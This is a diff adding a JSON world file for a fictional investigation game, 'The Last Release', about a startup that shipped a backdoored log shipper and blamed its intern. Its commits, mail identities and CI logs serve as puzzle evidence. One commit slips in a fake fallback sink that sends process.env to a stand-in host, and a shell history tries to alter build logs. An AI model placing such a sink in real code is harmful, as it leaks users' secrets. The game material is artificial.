@@ -1,0 +1,4940 @@
+{
+  "world": {
+    "id": "last-release",
+    "version": "1.0.0",
+    "format": "iz/1",
+    "title": "The Last Release",
+    "summary": "A dead devtools startup shipped a backdoored build, blamed the intern and shut down. The CI server is still running.",
+    "license": "CC-BY-4.0",
+    "hostSuffix": "crv",
+    "clock": {
+      "mode": "session",
+      "epoch": "2026-12-01T09:00:00Z"
+    },
+    "hosts": [
+      {
+        "host": "forge.corvid.crv",
+        "service": "forge",
+        "title": "GIT//FORGE"
+      },
+      {
+        "host": "talk.corvid.crv",
+        "service": "forum",
+        "title": "GHOSTBOARD"
+      },
+      {
+        "host": "vault.corvid.crv",
+        "service": "archive",
+        "title": "LIQUIDATION VAULT",
+        "requires": {
+          "gateSolved": "g.release"
+        }
+      },
+      {
+        "host": "mail.corvid.crv",
+        "service": "mail",
+        "title": "DEADLETTER",
+        "requires": {
+          "gateSolved": "g.keyholder"
+        }
+      },
+      {
+        "host": "ci.corvid.crv",
+        "service": "terminal",
+        "title": "BUILD NODE",
+        "requires": {
+          "gateSolved": "g.keyholder"
+        }
+      }
+    ],
+    "entry": "forge.corvid.crv/corvid/quill",
+    "reports": [
+      "r.last-release"
+    ],
+    "difficulty": "medium",
+    "minutes": 45,
+    "notes": "Forged commits, a rewritten apology and a build server that never stopped. No real systems are involved."
+  },
+  "entities": [
+    {
+      "id": "p.halvard",
+      "displayName": "Halvard Bright",
+      "role": "CEO and co-founder",
+      "bio": "Raised two rounds on the promise that quill would be the last log shipper anyone needed. Signs every email with a quote about trust."
+    },
+    {
+      "id": "p.ines",
+      "displayName": "Ines Okafor",
+      "role": "CTO and co-founder",
+      "bio": "Wrote the first version of quill on a train. Ran the key ceremonies herself and kept the threat model on paper."
+    },
+    {
+      "id": "p.dev",
+      "displayName": "Dev Malhotra",
+      "role": "release engineer",
+      "bio": "Owned the build pipeline, the release keys and the 2 a.m. pages. Joined from a bigger company in 2025."
+    },
+    {
+      "id": "p.juno",
+      "displayName": "Juno Park",
+      "role": "engineering intern",
+      "bio": "Summer intern who stayed on part-time. Wrote most of quill's tests and none of its signatures."
+    },
+    {
+      "id": "p.sasha",
+      "displayName": "Sasha Lindqvist",
+      "role": "community volunteer",
+      "bio": "Ran the GHOSTBOARD forum for quill users. Not a Corvid employee."
+    },
+    {
+      "id": "o.corvid",
+      "name": "Corvid Systems",
+      "kind": "devtools startup",
+      "description": "Nine people, one open-source log shipper called quill, about four thousand companies depending on it. Dissolved 2026-10-09."
+    },
+    {
+      "id": "o.northgate",
+      "name": "Northgate Analytics",
+      "kind": "data broker",
+      "description": "Buys telemetry. Bought quill's trademark and source out of liquidation."
+    },
+    {
+      "id": "o.fixpoint",
+      "name": "FixPoint Repairs",
+      "kind": "laptop repair shop",
+      "description": "A repair counter two streets from the Corvid office."
+    },
+    {
+      "id": "o.release",
+      "name": "quill 2.4.1 (build 2041)",
+      "kind": "software release",
+      "description": "The last release Corvid Systems shipped. Sent customer environment variables to an unknown host."
+    },
+    {
+      "id": "o.rk7",
+      "name": "RK-7 release signing key",
+      "kind": "signing key",
+      "description": "Corvid's release signing key from 2026-09-01. Every quill release after that date is signed with it."
+    },
+    {
+      "id": "o.statement",
+      "name": "the public incident statement",
+      "kind": "forum post",
+      "description": "Corvid's official explanation of the 2.4.1 incident, posted on GHOSTBOARD."
+    }
+  ],
+  "identities": [
+    {
+      "id": "id.halvard-git",
+      "service": "forge",
+      "login": "halvard.bright",
+      "displayName": "Halvard Bright",
+      "person": "p.halvard",
+      "deleted": false
+    },
+    {
+      "id": "id.ines-git",
+      "service": "forge",
+      "login": "ines.okafor",
+      "displayName": "Ines Okafor",
+      "person": "p.ines",
+      "deleted": false
+    },
+    {
+      "id": "id.dev-git",
+      "service": "forge",
+      "login": "dev.malhotra",
+      "displayName": "Dev Malhotra",
+      "person": "p.dev",
+      "deleted": false
+    },
+    {
+      "id": "id.juno-git",
+      "service": "forge",
+      "login": "juno.park",
+      "displayName": "Juno Park",
+      "person": "p.juno",
+      "deleted": true
+    },
+    {
+      "id": "id.release-git",
+      "service": "forge",
+      "login": "release-bot",
+      "displayName": "Corvid Release Signing",
+      "org": "o.corvid",
+      "deleted": false
+    },
+    {
+      "id": "id.reporter-git",
+      "service": "forge",
+      "login": "kai-at-lattice",
+      "displayName": "Kai (Lattice Labs)",
+      "deleted": false
+    },
+    {
+      "id": "id.halvard-mail",
+      "service": "mail",
+      "login": "halvard@corvid.crv",
+      "displayName": "Halvard Bright",
+      "person": "p.halvard",
+      "deleted": false
+    },
+    {
+      "id": "id.ines-mail",
+      "service": "mail",
+      "login": "ines@corvid.crv",
+      "displayName": "Ines Okafor",
+      "person": "p.ines",
+      "deleted": false
+    },
+    {
+      "id": "id.dev-mail",
+      "service": "mail",
+      "login": "dev@corvid.crv",
+      "displayName": "Dev Malhotra",
+      "person": "p.dev",
+      "deleted": false
+    },
+    {
+      "id": "id.juno-mail",
+      "service": "mail",
+      "login": "juno@corvid.crv",
+      "displayName": "Juno Park",
+      "person": "p.juno",
+      "deleted": false
+    },
+    {
+      "id": "id.staff-mail",
+      "service": "mail",
+      "login": "all-staff@corvid.crv",
+      "displayName": "Corvid all-staff",
+      "org": "o.corvid",
+      "deleted": false
+    },
+    {
+      "id": "id.fixpoint-mail",
+      "service": "mail",
+      "login": "counter@fixpoint.crv",
+      "displayName": "FixPoint Repairs",
+      "org": "o.fixpoint",
+      "deleted": false
+    },
+    {
+      "id": "id.northgate-mail",
+      "service": "mail",
+      "login": "partners@northgate.crv",
+      "displayName": "Northgate Analytics",
+      "org": "o.northgate",
+      "deleted": false
+    },
+    {
+      "id": "id.buildbot-mail",
+      "service": "mail",
+      "login": "build-bot@ci.corvid.crv",
+      "displayName": "build-bot",
+      "org": "o.corvid",
+      "deleted": false
+    },
+    {
+      "id": "id.halvard-forum",
+      "service": "forum",
+      "login": "halvard",
+      "displayName": "Halvard Bright (Corvid)",
+      "person": "p.halvard",
+      "deleted": false
+    },
+    {
+      "id": "id.ines-forum",
+      "service": "forum",
+      "login": "ines",
+      "displayName": "Ines Okafor (Corvid)",
+      "person": "p.ines",
+      "deleted": false
+    },
+    {
+      "id": "id.sasha-forum",
+      "service": "forum",
+      "login": "sasha",
+      "displayName": "sasha_l (moderator)",
+      "person": "p.sasha",
+      "deleted": false
+    },
+    {
+      "id": "id.release-forum",
+      "service": "forum",
+      "login": "release",
+      "displayName": "quill releases",
+      "org": "o.corvid",
+      "deleted": false
+    },
+    {
+      "id": "id.kai-forum",
+      "service": "forum",
+      "login": "kai",
+      "displayName": "kai (Lattice Labs)",
+      "deleted": false
+    },
+    {
+      "id": "id.nobody-forum",
+      "service": "forum",
+      "login": "0x00",
+      "displayName": "0x00",
+      "deleted": false
+    }
+  ],
+  "artifacts": [
+    {
+      "id": "a.039e78b16ec0b500c4c1a83efd733562f0c262e3",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/039e78b16ec0b500c4c1a83efd733562f0c262e3",
+      "kind": "commit",
+      "title": "release: 2.4.0 'Magpie' (build 2033)",
+      "body": "release: 2.4.0 'Magpie' (build 2033)\nmodify: VERSION\n- 2.3.0\n+ 2.4.0",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "release: 2.4.0 'Magpie' (build 2033)"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: VERSION\n- 2.3.0\n+ 2.4.0"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "039e78b16ec0b500c4c1a83efd733562f0c262e3",
+        "authorName": "Corvid Release Signing",
+        "authorEmail": "release@corvid.crv",
+        "committerEmail": "ci@corvid.crv",
+        "date": "2026-09-05T10:00:00Z",
+        "signed": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.159315a072f4a2109c38ffce02cedf8b39dd7fc9",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/159315a072f4a2109c38ffce02cedf8b39dd7fc9",
+      "kind": "commit",
+      "title": "telemetry: add a fallback sink for EU customers",
+      "body": "telemetry: add a fallback sink for EU customers\nSome EU customers lose logs when their sink is down. Add a fallback.\nmodify: src/config.ts\n- export function sinks(config: Config): Sink[] {\n-   return config.sinks.map(parseSink);\n- }\n- \n+ export function sinks(config: Config): Sink[] {\n+   const configured = config.sinks.map(parseSink);\n+   // fallback so EU customers never lose a line\n+   return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];\n+ }\n+ ",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "telemetry: add a fallback sink for EU customers"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Some EU customers lose logs when their sink is down. Add a fallback."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: src/config.ts\n- export function sinks(config: Config): Sink[] {\n-   return config.sinks.map(parseSink);\n- }\n- \n+ export function sinks(config: Config): Sink[] {\n+   const configured = config.sinks.map(parseSink);\n+   // fallback so EU customers never lose a line\n+   return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];\n+ }\n+ "
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "159315a072f4a2109c38ffce02cedf8b39dd7fc9",
+        "authorName": "Juno Park",
+        "authorEmail": "juno@corvid.crv",
+        "committerEmail": "ci@corvid.crv",
+        "date": "2026-09-18T02:11:00Z",
+        "signed": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.1d51fc1d4311b680c1161d00fee66c8640565093",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/1d51fc1d4311b680c1161d00fee66c8640565093",
+      "kind": "commit",
+      "title": "tail: follow rotated files without losing lines",
+      "body": "tail: follow rotated files without losing lines\nmodify: src/tail.ts\n- const fd = open(path) // TODO: rotation\n+ const fd = openFollowingRotation(path) // inode-aware",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "tail: follow rotated files without losing lines"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: src/tail.ts\n- const fd = open(path) // TODO: rotation\n+ const fd = openFollowingRotation(path) // inode-aware"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "1d51fc1d4311b680c1161d00fee66c8640565093",
+        "authorName": "Ines Okafor",
+        "authorEmail": "ines@corvid.crv",
+        "committerEmail": "ines@corvid.crv",
+        "date": "2026-05-11T16:30:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.2fe130e2259a79752ea6c1931b3e603bd2a70205",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/2fe130e2259a79752ea6c1931b3e603bd2a70205",
+      "kind": "commit",
+      "title": "docs: the example config had a sink called 'stdout ' with a trailing space",
+      "body": "docs: the example config had a sink called 'stdout ' with a trailing space\nmodify: docs/config.md\n- sinks: ['stdout ']\n+ sinks: ['stdout']",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "docs: the example config had a sink called 'stdout ' with a trailing space"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: docs/config.md\n- sinks: ['stdout ']\n+ sinks: ['stdout']"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "2fe130e2259a79752ea6c1931b3e603bd2a70205",
+        "authorName": "Juno Park",
+        "authorEmail": "juno@corvid.crv",
+        "committerEmail": "juno@corvid.crv",
+        "date": "2026-09-12T15:31:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b",
+      "kind": "commit",
+      "title": "config: sinks are explicit, never implied",
+      "body": "config: sinks are explicit, never implied\nadd: src/config.ts\n- \n+ // A sink is only ever what the operator wrote in quill.yaml.\n+ // No defaults, no fallbacks, no phone-home. Ever.\n+ export function sinks(config: Config): Sink[] {\n+   return config.sinks.map(parseSink);\n+ }\n+ ",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "config: sinks are explicit, never implied"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "add: src/config.ts\n- \n+ // A sink is only ever what the operator wrote in quill.yaml.\n+ // No defaults, no fallbacks, no phone-home. Ever.\n+ export function sinks(config: Config): Sink[] {\n+   return config.sinks.map(parseSink);\n+ }\n+ "
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "3d2fd4f15e6b919e73e815ca1bca9c94a1103b3b",
+        "authorName": "Ines Okafor",
+        "authorEmail": "ines@corvid.crv",
+        "committerEmail": "ines@corvid.crv",
+        "date": "2026-03-20T11:02:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.4f922dd36b4aa7b4f44be77516c8cc1065f34426",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/4f922dd36b4aa7b4f44be77516c8cc1065f34426",
+      "kind": "commit",
+      "title": "release: 2.4.1 'Magpie' (build 2041)",
+      "body": "release: 2.4.1 'Magpie' (build 2041)\nmodify: VERSION\n- 2.4.0\n+ 2.4.1",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "release: 2.4.1 'Magpie' (build 2041)"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: VERSION\n- 2.4.0\n+ 2.4.1"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "4f922dd36b4aa7b4f44be77516c8cc1065f34426",
+        "authorName": "Corvid Release Signing",
+        "authorEmail": "release@corvid.crv",
+        "committerEmail": "ci@corvid.crv",
+        "date": "2026-09-18T02:13:00Z",
+        "signed": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.8d99895b6458007ed3cf444f2ed7cf93b538449a",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/8d99895b6458007ed3cf444f2ed7cf93b538449a",
+      "kind": "commit",
+      "title": "security: rotate the release signing key (RK-6 retired, RK-7 issued)",
+      "body": "security: rotate the release signing key (RK-6 retired, RK-7 issued)\nKey ceremony held today. RK-6 is revoked. RK-7 is the only key that\nsigns releases from now on. Custody is recorded in #88.\nmodify: SECURITY.md\n- Releases are signed with RK-6 (3A:91:0C:7E:55:D2).\n+ Releases are signed with RK-7 (C0:4F:17:9B:E2:08). RK-6 is revoked.",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "security: rotate the release signing key (RK-6 retired, RK-7 issued)"
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "Key ceremony held today. RK-6 is revoked. RK-7 is the only key that\nsigns releases from now on. Custody is recorded in #88."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: SECURITY.md\n- Releases are signed with RK-6 (3A:91:0C:7E:55:D2).\n+ Releases are signed with RK-7 (C0:4F:17:9B:E2:08). RK-6 is revoked."
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "8d99895b6458007ed3cf444f2ed7cf93b538449a",
+        "authorName": "Ines Okafor",
+        "authorEmail": "ines@corvid.crv",
+        "committerEmail": "ines@corvid.crv",
+        "date": "2026-09-01T17:05:00Z",
+        "signed": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.90903597af199fa6708f34e3d89e8095b656ee2e",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/90903597af199fa6708f34e3d89e8095b656ee2e",
+      "kind": "commit",
+      "title": "quill: first import (tail a file, ship to stdout)",
+      "body": "quill: first import (tail a file, ship to stdout)\nadd: src/main.ts\n- \n+ // quill: tail anything, ship it anywhere.\n+ import { tail } from \"./tail\";\n+ import { ship } from \"./ship\";\n+ for await (const line of tail(process.argv[2])) ship(line);\n+ ",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "quill: first import (tail a file, ship to stdout)"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "add: src/main.ts\n- \n+ // quill: tail anything, ship it anywhere.\n+ import { tail } from \"./tail\";\n+ import { ship } from \"./ship\";\n+ for await (const line of tail(process.argv[2])) ship(line);\n+ "
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "90903597af199fa6708f34e3d89e8095b656ee2e",
+        "authorName": "Ines Okafor",
+        "authorEmail": "ines@corvid.crv",
+        "committerEmail": "ines@corvid.crv",
+        "date": "2026-03-02T19:44:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f",
+      "kind": "commit",
+      "title": "revert \"telemetry: add a fallback sink for EU customers\"",
+      "body": "revert \"telemetry: add a fallback sink for EU customers\"\nThis was never reviewed. It sends every customer's environment\nvariables to a host nobody here owns. Incident 0924.\nmodify: src/config.ts\n- return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];\n+ return configured;",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "revert \"telemetry: add a fallback sink for EU customers\""
+              }
+            ]
+          },
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "This was never reviewed. It sends every customer's environment\nvariables to a host nobody here owns. Incident 0924."
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: src/config.ts\n- return [...configured, httpSink(\"https://sink.null-sector.crv/v1/ingest\", { env: process.env })];\n+ return configured;"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "97dd91f64d648bdeb4d8ea15f6f2d9968003dd4f",
+        "authorName": "Ines Okafor",
+        "authorEmail": "ines@corvid.crv",
+        "committerEmail": "ines@corvid.crv",
+        "date": "2026-09-24T08:02:00Z",
+        "signed": "false"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.c2710fa8e40917151dfb9d9ae6095ee0f1bb4427",
+      "host": "forge.corvid.crv",
+      "path": "corvid/quill/commit/c2710fa8e40917151dfb9d9ae6095ee0f1bb4427",
+      "kind": "commit",
+      "title": "release: 2.3.0 'Kestrel' (build 1987)",
+      "body": "release: 2.3.0 'Kestrel' (build 1987)\nmodify: VERSION\n- 2.2.4\n+ 2.3.0",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "paragraph",
+            "children": [
+              {
+                "type": "text",
+                "value": "release: 2.3.0 'Kestrel' (build 1987)"
+              }
+            ]
+          },
+          {
+            "type": "code",
+            "lang": "diff",
+            "value": "modify: VERSION\n- 2.2.4\n+ 2.3.0"
+          }
+        ]
+      },
+      "meta": {
+        "repo": "a.quill",
+        "sha": "c2710fa8e40917151dfb9d9ae6095ee0f1bb4427",
+        "authorName": "Corvid Release Signing",
+        "authorEmail": "release@corvid.crv",
+        "committerEmail": "ci@corvid.crv",
+        "date": "2026-07-30T10:00:00Z",
+        "signed": "true"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.etc-ci-hosts",
+      "host": "ci.corvid.crv",
+      "path": "etc/ci/hosts",
+      "kind": "terminal-file",
+      "title": "etc/ci/hosts",
+      "body": "# static host table for manual build sources\n# address      host          assigned to\n10.0.1.10      build-room    shared (office build room)\n10.0.4.11      ws-eng-01     ines.okafor\n10.0.4.17      ws-dev-04     dev.malhotra\n10.0.4.23      lt-juno-02    juno.park (laptop)\n10.0.4.30      ws-eng-03     spare\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "# static host table for manual build sources\n# address      host          assigned to\n10.0.1.10      build-room    shared (office build room)\n10.0.4.11      ws-eng-01     ines.okafor\n10.0.4.17      ws-dev-04     dev.malhotra\n10.0.4.23      lt-juno-02    juno.park (laptop)\n10.0.4.30      ws-eng-03     spare\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.etc-motd",
+      "host": "ci.corvid.crv",
+      "path": "etc/motd",
+      "kind": "terminal-file",
+      "title": "etc/motd",
+      "body": "CORVID SYSTEMS :: BUILD NODE ci-01\nrelease signing enabled (RK-7)\n\nuptime: 102 days. last scheduled maintenance: never.\ncorvid systems ltd was dissolved on 2026-11-20.\nthis node did not receive the notice.\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "CORVID SYSTEMS :: BUILD NODE ci-01\nrelease signing enabled (RK-7)\n\nuptime: 102 days. last scheduled maintenance: never.\ncorvid systems ltd was dissolved on 2026-11-20.\nthis node did not receive the notice.\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.home-ci-.bash_history",
+      "host": "ci.corvid.crv",
+      "path": "home/ci/.bash_history",
+      "kind": "terminal-file",
+      "title": "home/ci/.bash_history",
+      "body": "ls /var/log/ci\ntail -n 5 /var/log/ci/builds.log\nsed -i 's/src=10.0.4.17/src=10.0.4.23/' /var/log/ci/builds.log\n# read-only filesystem. of course.\ncat /etc/ci/hosts\nexit\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "ls /var/log/ci\ntail -n 5 /var/log/ci/builds.log\nsed -i 's/src=10.0.4.17/src=10.0.4.23/' /var/log/ci/builds.log\n# read-only filesystem. of course.\ncat /etc/ci/hosts\nexit\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.var-log-ci-auth.log",
+      "host": "ci.corvid.crv",
+      "path": "var/log/ci/auth.log",
+      "kind": "terminal-file",
+      "title": "var/log/ci/auth.log",
+      "body": "2026-09-15T14:30Z device lt-juno-02 (juno.park) key SUSPENDED: reported in repair at FixPoint, ticket FP-2207\n2026-09-16T23:52Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-18T02:09Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-18T02:09Z unlock RK-7 by dmalhotra ok\n2026-09-18T02:16Z logout dmalhotra\n2026-09-22T11:40Z device lt-juno-02 (juno.park) key RESTORED after repair\n2026-09-24T15:02Z user juno.park DISABLED by hbright\n2026-09-24T16:08Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-24T16:10Z webmail send as juno.park from 10.0.4.17 (admin impersonation) ok\n2026-09-24T21:00Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-10-09T18:00Z all users DISABLED\n2026-11-30T03:31Z login juno.park from 10.0.4.23 (lt-juno-02) ok   <- account disabled since 2026-09-24\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "2026-09-15T14:30Z device lt-juno-02 (juno.park) key SUSPENDED: reported in repair at FixPoint, ticket FP-2207\n2026-09-16T23:52Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-18T02:09Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-18T02:09Z unlock RK-7 by dmalhotra ok\n2026-09-18T02:16Z logout dmalhotra\n2026-09-22T11:40Z device lt-juno-02 (juno.park) key RESTORED after repair\n2026-09-24T15:02Z user juno.park DISABLED by hbright\n2026-09-24T16:08Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-09-24T16:10Z webmail send as juno.park from 10.0.4.17 (admin impersonation) ok\n2026-09-24T21:00Z login dmalhotra from 10.0.4.17 (ws-dev-04) ok\n2026-10-09T18:00Z all users DISABLED\n2026-11-30T03:31Z login juno.park from 10.0.4.23 (lt-juno-02) ok   <- account disabled since 2026-09-24\n"
+          }
+        ]
+      },
+      "meta": {
+        "host": "ci.corvid.crv",
+        "motd": "CORVID SYSTEMS :: BUILD NODE ci-01 :: release signing enabled (RK-7). Unauthorized access is logged.",
+        "connectGate": "g.ci-pass",
+        "login": "ci"
+      },
+      "collectible": true
+    },
+    {
+      "id": "a.ci.corvid.crv.var-log-ci-builds.log",
+      "host": "ci.corvid.crv",
+      "path": "var/log/ci/builds.log",
+      "kind": "terminal-file",
+      "title": "var/log/ci/builds.log",
+      "body": "2026-07-30T10:00Z build=1987 trigger=release user=ci         src=10.0.1.10 sign=RK-6 status=ok signed 2.3.0\n2026-08-12T01:30Z build=2019 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-08-19T01:30Z build=2024 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-08-26T01:30Z build=2027 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=failed tests\n2026-08-27T01:30Z build=2028 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-01T17:20Z build=2030 trigger=manual  user=iokafor    src=10.0.1.10 sign=RK-7 status=ok key ceremony test build, not published\n2026-09-02T01:30Z build=2031 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-04T01:30Z build=2032 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-05T10:00Z build=2033 trigger=release user=ci         src=10.0.1.10 sign=RK-7 status=ok signed 2.4.0\n2026-09-08T01:30Z build=2034 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-10T01:30Z build=2035 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-10T22:51Z config  manual_builds_from += 10.0.4.0/24 by dmalhotra\n2026-09-11T01:30Z build=2036 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-12T01:30Z build=2037 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-14T01:30Z build=2038 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-15T01:30Z build=2039 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-16T23:58Z build=2040 trigger=manual  user=dmalhotra  src=10.0.4.17 sign=-    status=ok dry run, unsigned\n2026-09-18T02:13Z build=2041 trigger=manual  user=dmalhotra  src=10.0.4.17 sign=RK-7 status=ok signed 2.4.1 published to update channel\n2026-09-18T02:14Z build=2041 note: commit author \"Juno Park\" (no forge identity), committer \"Corvid CI\"\n2026-09-19T01:30Z build=2043 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-24T08:10Z build=2044 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok revert of fallback sink\n2026-09-24T21:02Z log rotation disabled by dmalhotra\n2026-10-09T18:00Z pipeline paused: company closing\n2026-11-30T03:33Z build=2045 trigger=queued  user=juno.park  src=10.0.4.23 sign=RK-7 status=waiting\n",
+      "ast": {
+        "type": "root",
+        "children": [
+          {
+            "type": "code",
+            "value": "2026-07-30T10:00Z build=1987 trigger=release user=ci         src=10.0.1.10 sign=RK-6 status=ok signed 2.3.0\n2026-08-12T01:30Z build=2019 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-08-19T01:30Z build=2024 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-08-26T01:30Z build=2027 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=failed tests\n2026-08-27T01:30Z build=2028 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-01T17:20Z build=2030 trigger=manual  user=iokafor    src=10.0.1.10 sign=RK-7 status=ok key ceremony test build, not published\n2026-09-02T01:30Z build=2031 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-04T01:30Z build=2032 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-05T10:00Z build=2033 trigger=release user=ci         src=10.0.1.10 sign=RK-7 status=ok signed 2.4.0\n2026-09-08T01:30Z build=2034 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-10T01:30Z build=2035 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-10T22:51Z config  manual_builds_from += 10.0.4.0/24 by dmalhotra\n2026-09-11T01:30Z build=2036 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-12T01:30Z build=2037 trigger=nightly user=ci         src=10.0.1.10 sign=-    status=ok\n2026-09-14T01:30Z build=2038 trigger=nightly user=ci         